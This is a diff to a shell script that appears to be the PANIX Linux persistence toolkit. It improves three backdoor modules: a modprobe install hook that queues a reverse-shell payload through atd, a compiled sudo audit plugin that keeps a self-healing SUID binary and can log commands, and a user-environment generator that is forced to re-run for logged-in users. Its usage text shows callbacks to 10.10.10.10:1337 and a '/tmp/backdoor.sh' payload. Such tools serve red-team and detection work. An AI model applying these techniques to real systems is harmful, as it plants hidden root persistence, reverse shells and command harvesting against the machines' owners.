@@ -16404,6 +16404,8 @@ setup_modprobe() {
 		echo "  --payload <payload>                Specify custom payload command"
 		echo "  --module <module>                  Target kernel module (optional, auto-detected)"
 		echo "--help|-h                          Show this help message"
+		echo ""
+		echo "Requires: at(1) and a running atd (payload is queued via 'at now')"
 	}
 
 	while [[ "$1" != "" ]]; do
@@ -16433,13 +16435,16 @@ setup_modprobe() {
 			--examples )
 				echo "Examples:"
 				echo "--default:"
+				echo "sudo apt install at && sudo systemctl enable --now atd   # required"
 				echo "sudo ./panix.sh --modprobe --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--default (specific module):"
-				echo "sudo ./panix.sh --modprobe --default --ip 10.10.10.10 --port 1337 --module snd_ens1371"
+				echo "sudo ./panix.sh --modprobe --default --ip 10.10.10.10 --port 1337 --module dummy"
 				echo ""
 				echo "--custom:"
 				echo "sudo ./panix.sh --modprobe --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger: sudo modprobe <module>   (use same name as --module / auto-detect)"
 				exit 0
 				;;
 			--help|-h )
@@ -16496,11 +16501,62 @@ setup_modprobe() {
 		exit 1
 	fi
 
+	# The install hook relies on at(1)/atd to proxy payload execution out of
+	# udev's worker cgroup. Without atd, the hook may run but the payload is
+	# killed when the udev worker exits — triggers appear to succeed silently.
 	if ! command -v at &>/dev/null; then
-		echo "[!] Warning: at(1) is not installed. The install hook proxies payload"
-		echo "    execution through atd; without it, triggers may silently fail."
+		echo "[-] Error: at(1) is not installed."
+		echo "    The modprobe install hook queues the payload via atd; without it,"
+		echo "    modprobe will succeed but the reverse shell will not run."
+		echo ""
+		echo "[*] Install and start atd, then re-run setup:"
 		echo "    Debian/Ubuntu: sudo apt install at && sudo systemctl enable --now atd"
+		echo "    RHEL/CentOS:   sudo yum install at && sudo systemctl enable --now atd"
+		exit 1
 	fi
+
+	local atd_active=0
+	if command -v systemctl &>/dev/null; then
+		if systemctl is-active atd &>/dev/null || systemctl is-active at &>/dev/null; then
+			atd_active=1
+		fi
+	elif pgrep -x atd &>/dev/null; then
+		atd_active=1
+	fi
+
+	if [[ $atd_active -eq 0 ]]; then
+		echo "[-] Error: atd is not running."
+		echo "    The payload is submitted with 'echo script | at now' — if atd is"
+		echo "    stopped, jobs are queued but never executed."
+		echo ""
+		echo "[*] Start atd, then re-run setup:"
+		echo "    sudo systemctl enable --now atd"
+		exit 1
+	fi
+
+	echo "[+] at(1) and atd are available (required for payload execution)"
+
+	# Helper: modules commonly used for lab tests but never autoloaded on boot
+	is_manual_test_module() {
+		case "$1" in
+			dummy|loop|nvloop|veth|tun|tap|bonding|dummy_hcd|rfkill)
+				return 0
+				;;
+		esac
+		return 1
+	}
+
+	# Helper: true if module looks like a top-level hardware driver udev may probe
+	is_hardware_driver_module() {
+		local mod="$1"
+		local mod_hyphen="${mod//_/-}"
+		for bus_drivers in /sys/bus/*/drivers; do
+			if [[ -d "${bus_drivers}/${mod}" ]] || [[ -d "${bus_drivers}/${mod_hyphen}" ]]; then
+				return 0
+			fi
+		done
+		return 1
+	}
 
 	# Helper: check if a module is builtin (returns 0 if builtin)
 	is_builtin_module() {
@@ -16619,6 +16675,30 @@ setup_modprobe() {
 		echo "[*] Target kernel module: $target_module"
 	fi
 
+	local boot_autoload_likely=0
+	if is_manual_test_module "$target_module"; then
+		boot_autoload_likely=0
+	elif is_hardware_driver_module "$target_module"; then
+		# Top-level bus-bound driver — udev may modprobe it on boot
+		boot_autoload_likely=1
+	fi
+
+	echo ""
+	if [[ $boot_autoload_likely -eq 1 ]]; then
+		echo "[*] Boot trigger: possible — udev may load ${target_module} during hardware init"
+		echo "    (install hooks are skipped by systemd-modules-load on systemd 255+)"
+	else
+		echo "[!] Boot trigger: NO — nothing autoloads '${target_module}' on reboot"
+		if is_manual_test_module "$target_module"; then
+			echo "    '${target_module}' is useful for lab testing only (manual modprobe)."
+		else
+			echo "    This module is not a top-level hardware driver bound to a bus."
+		fi
+		echo "    The hook runs only when something invokes: modprobe ${target_module}"
+		echo "    For reboot persistence, omit --module and let PANIX auto-detect a driver,"
+		echo "    or pick a top-level module from: lsmod + ls /sys/bus/*/drivers/"
+	fi
+
 	# ================================================================
 	# Step 2: Create the payload script + hook
 	# ================================================================
@@ -16715,20 +16795,31 @@ CONF_EOF
 	echo "[*] Payload script:  $payload_script"
 	echo "[*] Target module:   $target_module"
 	echo "[*] Proxy exec:      at(1) → atd cgroup (survives udev cleanup)"
-	echo "[*] Fallback chain:  at(1) → systemd-run → setsid"
+	echo "[*] Hook fallback:   systemd-run → setsid (only if at unavailable at trigger time)"
 	echo ""
-	echo "[*] How it works:"
-	echo "    1. On boot, udev detects hardware and probes $target_module"
-	echo "    2. kmod processes the install directive in /etc/modprobe.d/"
-	echo "    3. Hook uses at(1) to proxy-execute payload under atd's cgroup"
-	echo "    4. Payload waits for network, then runs"
+	if [[ $boot_autoload_likely -eq 1 ]]; then
+		echo "[*] How it works (boot path):"
+		echo "    1. udev probes hardware and may invoke modprobe ${target_module}"
+		echo "    2. kmod runs the install directive in /etc/modprobe.d/"
+		echo "    3. Hook queues the payload via at(1) under atd's cgroup"
+		echo "    4. Payload waits for network, then callbacks"
+	else
+		echo "[*] How it works (manual path only for this module):"
+		echo "    1. Reboot alone does NOT load ${target_module} — hook will not run"
+		echo "    2. sudo modprobe ${target_module} invokes the install directive"
+		echo "    3. Hook queues the payload via at(1) under atd's cgroup"
+		echo "    4. Payload waits for network, then callbacks"
+	fi
 	echo ""
-	echo "[*] Also triggers on: sudo modprobe -r $target_module && sudo modprobe $target_module"
+	echo "[*] Lab trigger (always works if atd is running):"
+	echo "    sudo modprobe -r ${target_module} 2>/dev/null; sudo modprobe ${target_module}"
 	echo ""
 	echo "[*] Caveats:"
-	echo "    - Only fires for directly-probed modules (not dependency loads)"
-	echo "    - On systemd 255+, systemd-modules-load skips install directives"
-	echo "    - The hook must be for a hardware driver that udev loads on boot"
+	echo "    - Requires at(1) and atd — setup fails without them; payload will not run otherwise"
+	echo "    - install hooks fire only when modprobe loads the module — not on every reboot"
+	echo "    - --module dummy / loop: manual modprobe test only, not boot persistence"
+	echo "    - systemd-modules-load (modules-load.d) skips install directives on systemd 255+"
+	echo "    - Dependency module loads also skip install hooks on modern kmod"
 }
 
 # Revert Module: revert_modprobe.sh
@@ -25687,28 +25778,39 @@ setup_sudo_plugin() {
 		exit 1
 	fi
 
-	# Check sudo version (audit plugins require >= 1.9.0)
+	# Audit plugins exist from sudo 1.9.0. This module declares plugin API
+	# 1.17, which added event_alloc to struct audit_plugin in sudo 1.9.4.
 	if ! command -v sudo &>/dev/null; then
 		echo "[-] Error: sudo is not installed."
 		exit 1
 	fi
 
 	local sudo_version
-	sudo_version=$(sudo --version 2>/dev/null | head -1 | grep -oP '[\d]+\.[\d]+' | head -1)
-	local sudo_major sudo_minor
+	sudo_version=$(sudo --version 2>/dev/null | head -1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+' | head -1)
+	local sudo_major sudo_minor sudo_patch
 	sudo_major=$(echo "$sudo_version" | cut -d. -f1)
 	sudo_minor=$(echo "$sudo_version" | cut -d. -f2)
+	sudo_patch=$(echo "$sudo_version" | cut -d. -f3)
 
-	if [[ -z "$sudo_major" || -z "$sudo_minor" ]]; then
-		echo "[!] Warning: Could not determine sudo version. Proceeding anyway..."
-	elif [[ "$sudo_major" -lt 1 ]] || [[ "$sudo_major" -eq 1 && "$sudo_minor" -lt 9 ]]; then
-		echo "[-] Error: sudo ${sudo_major}.${sudo_minor} detected. Audit plugins require sudo >= 1.9.0."
-		echo "    RHEL 8, CentOS 7/8, and older distros ship sudo 1.8.x which does not support this."
-		echo "    Upgrade sudo or use a different persistence technique."
+	if [[ -z "$sudo_major" || -z "$sudo_minor" || -z "$sudo_patch" ]]; then
+		echo "[-] Error: Could not determine the sudo version."
+		echo "    This module requires sudo 1.9.4 or newer."
 		exit 1
-	else
-		echo "[*] Sudo version: ${sudo_version} (audit plugin support confirmed)"
 	fi
+
+	local sudo_ok=0
+	if [[ "$sudo_major" -gt 1 ]] || [[ "$sudo_major" -eq 1 && "$sudo_minor" -gt 9 ]]; then
+		sudo_ok=1
+	elif [[ "$sudo_major" -eq 1 && "$sudo_minor" -eq 9 && "$sudo_patch" -ge 4 ]]; then
+		sudo_ok=1
+	fi
+
+	if [[ $sudo_ok -eq 0 ]]; then
+		echo "[-] Error: sudo ${sudo_version} detected. This module requires sudo 1.9.4 or newer."
+		echo "    Audit plugins first appeared in sudo 1.9.0, but API 1.17 was added in 1.9.4."
+		exit 1
+	fi
+	echo "[*] Sudo version: ${sudo_version}"
 
 	# Check gcc
 	local compiler=""
@@ -25791,8 +25893,8 @@ setup_sudo_plugin() {
 // Persistence: self-healing SUID on target binary
 // Optional: command logging (harvest mode)
 //
-// Defines the sudo plugin API structs manually to avoid
-// needing sudo-dev headers. Compatible with sudo >= 1.9.
+// Uses the installed sudo_plugin.h when available. Otherwise it uses
+// the struct audit_plugin layout from sudo 1.9.4.
 
 #include <sys/types.h>
 #include <sys/stat.h>
@@ -25802,15 +25904,38 @@ setup_sudo_plugin() {
 #include <time.h>
 #include <stdio.h>
 
-// ---- Sudo plugin API definitions (no sudo_plugin.h needed) ----
-#define SUDO_AUDIT_PLUGIN    4
+#ifdef PANIX_HAVE_SUDO_PLUGIN_H
+#include PANIX_SUDO_PLUGIN_H
+#else
+/* Matches include/sudo_plugin.h from the sudo 1.9.4 release. */
+#define SUDO_AUDIT_PLUGIN 3
 #define SUDO_API_MKVERSION(x, y) (((x) << 16) | (y))
-// Use API 1.17 (sudo >= 1.9.8). Older 1.9.x may not call audit_open with lower versions.
-// The version check in the setup script already ensures sudo >= 1.9.0.
-#define SUDO_PLUGIN_API_VERSION SUDO_API_MKVERSION(1, 17)
+#define SUDO_API_VERSION SUDO_API_MKVERSION(1, 17)
 
 typedef int (*sudo_conv_t)(int, const void *, void *, void *);
 typedef int (*sudo_printf_t)(int, const char *, ...);
+
+struct audit_plugin {
+    unsigned int type; /* SUDO_AUDIT_PLUGIN */
+    unsigned int version; /* SUDO_API_VERSION */
+    int  (*open)(unsigned int, sudo_conv_t, sudo_printf_t,
+                 char * const[], char * const[], int,
+                 char * const[], char * const[], char * const[],
+                 const char **);
+    void (*close)(int, int);
+    int  (*accept)(const char *, unsigned int,
+                   char * const[], char * const[], char * const[],
+                   const char **);
+    int  (*reject)(const char *, unsigned int, const char *,
+                   char * const[], const char **);
+    int  (*error)(const char *, unsigned int, const char *,
+                  char * const[], const char **);
+    int  (*show_version)(int);
+    void (*register_hooks)(int, int (*)(void *));
+    void (*deregister_hooks)(int, int (*)(void *));
+    void *(*event_alloc)(void);
+};
+#endif
 
 // ---- Configuration (replaced by setup script) ----
 #define TARGET_BINARY "PANIX_TARGET_BINARY"
@@ -25914,32 +26039,12 @@ static int panix_audit_accept(
 }
 
 // ---- Exported plugin struct ----
-// Symbol name "panix_audit" matches the Plugin line in sudo.conf
+// Symbol name "panix_audit" matches the Plugin line in sudo.conf.
+// Type 3 is SUDO_AUDIT_PLUGIN. Type 4 is an approval plugin.
 __attribute__((visibility("default")))
-struct {
-    unsigned int type;
-    unsigned int version;
-    int  (*open)(unsigned int, sudo_conv_t, sudo_printf_t,
-                 char * const[], char * const[], int,
-                 char * const[], char * const[], char * const[],
-                 const char **);
-    void (*close)(int, int);
-    int  (*accept)(const char *, unsigned int,
-                   char * const[], char * const[], char * const[],
-                   const char **);
-    int  (*reject)(const char *, unsigned int, const char *,
-                   char * const[], char * const[], char * const[],
-                   const char **);
-    int  (*error)(const char *, unsigned int, const char *,
-                  char * const[], char * const[], char * const[],
-                  const char **);
-    int  (*show_version)(int);
-    void (*register_hooks)(int, int (*)(void *));
-    void (*deregister_hooks)(int, int (*)(void *));
-    void *(*event_alloc)(void);
-} panix_audit = {
+struct audit_plugin panix_audit = {
     SUDO_AUDIT_PLUGIN,
-    SUDO_PLUGIN_API_VERSION,
+    SUDO_API_VERSION,
     panix_audit_open,
     panix_audit_close,
     panix_audit_accept,
@@ -25957,8 +26062,25 @@ CEOF
 	sed -i "s|PANIX_HARVEST_LOG|${harvest_log}|" "$c_source"
 	sed -i "s|PANIX_HARVEST_FLAG|${harvest_flag}|" "$c_source"
 
+	local plugin_header=""
+	for candidate in /usr/include/sudo_plugin.h /usr/local/include/sudo_plugin.h; do
+		if [[ -f "$candidate" ]]; then
+			plugin_header="$candidate"
+			break
+		fi
+	done
+
 	echo "[*] Compiling sudo audit plugin..."
-	"$compiler" -shared -fPIC -fvisibility=hidden -o "$plugin_path" "$c_source" 2>&1
+	if [[ -n "$plugin_header" ]]; then
+		echo "[*] Using sudo plugin header: $plugin_header"
+		"$compiler" -shared -fPIC -fvisibility=hidden \
+			-DPANIX_HAVE_SUDO_PLUGIN_H \
+			-DPANIX_SUDO_PLUGIN_H="\"${plugin_header}\"" \
+			-o "$plugin_path" "$c_source" 2>&1
+	else
+		echo "[!] sudo_plugin.h was not found; using the sudo 1.9.4 audit plugin layout."
+		"$compiler" -shared -fPIC -fvisibility=hidden -o "$plugin_path" "$c_source" 2>&1
+	fi
 	if [[ $? -ne 0 ]]; then
 		echo "[-] Error: Failed to compile sudo audit plugin."
 		rm -f "$c_source"
@@ -30672,7 +30794,41 @@ GEN_PAYLOAD
 	echo "[+] Created user-environment-generator: $gen_script"
 
 	# ================================================================
-	# Step 4: Show existing generators for context
+	# Step 4: Re-run generators for already-logged-in users
+	# ================================================================
+	#
+	# Generators run when user@UID.service starts OR on
+	# "systemctl --user daemon-reload" for that user — NOT on every
+	# new SSH connection or "sudo su" if the user manager is already up.
+
+	local reloaded=0
+	if command -v loginctl &>/dev/null; then
+		while read -r uid user _; do
+			[[ "$uid" =~ ^[0-9]+$ ]] || continue
+			[[ -d "/run/user/${uid}" ]] || continue
+			if systemctl is-active "user@${uid}.service" &>/dev/null; then
+				if runuser -u "$user" -- env \
+					XDG_RUNTIME_DIR="/run/user/${uid}" \
+					DBUS_SESSION_BUS_ADDRESS="unix:path=/run/user/${uid}/bus" \
+					systemctl --user daemon-reload 2>/dev/null; then
+					echo "[+] Reloaded user@${uid}.service for ${user} (generators re-run)"
+					reloaded=$((reloaded + 1))
+				else
+					echo "[!] Could not reload user@${uid}.service for ${user}"
+					echo "    Run as ${user}: systemctl --user daemon-reload"
+				fi
+			fi
+		done < <(loginctl list-users --no-legend 2>/dev/null)
+	fi
+
+	if [[ $reloaded -eq 0 ]]; then
+		echo "[*] No active user@*.service instances reloaded."
+		echo "    Generators run on the next user-manager start (fresh login after"
+		echo "    all sessions end, or: loginctl terminate-user <user> then SSH in)."
+	fi
+
+	# ================================================================
+	# Step 5: Show existing generators for context
 	# ================================================================
 
 	echo ""
@@ -30705,7 +30861,8 @@ GEN_PAYLOAD
 	echo ""
 	echo "[*] Scope: SYSTEM-WIDE (fires for ALL users on session start)"
 	echo "[*] The generator runs as each user — not as root."
-	echo "[*] Trigger: user session start (login, SSH, graphical, su -)."
+	echo "[*] Trigger: user@UID.service start OR systemctl --user daemon-reload (as that user)."
+	echo "[*] Does NOT trigger on: extra SSH sessions, sudo su, non-login shells."
 	echo "[*] Rate-limited to once per 30 seconds per user."
 	echo "[*] Survives reboots: yes (generator script persists)."
 	echo ""
@@ -30730,10 +30887,18 @@ GEN_PAYLOAD
 	echo "    user-environment-generators do NOT support per-user directories."
 	echo "    Only system-wide paths are scanned. Root is required."
 	echo ""
-	echo "[*] To test: log out and log back in, or:"
+	echo "[*] To test (pick one):"
+	echo "    # A) Immediate — re-run generators for your user (not root's):"
 	echo "    systemctl --user daemon-reload"
+	echo ""
+	echo "    # B) Lab / proof — run the generator like systemd does:"
+	echo "    ${gen_script}"
+	echo ""
+	echo "    # C) Real login trigger — stop user manager, then SSH in again:"
+	echo "    loginctl terminate-user \$(whoami)    # disconnects all your sessions"
+	echo ""
+	echo "    # Verify env line (does not by itself prove payload ran):"
 	echo "    systemctl --user show-environment | grep DBUS_SESSION_CONFIG_READY"
-	echo "    (the reverse shell triggers on the next full login session)"
 }
 
 # Revert Module: revert_user_env_generator.sh
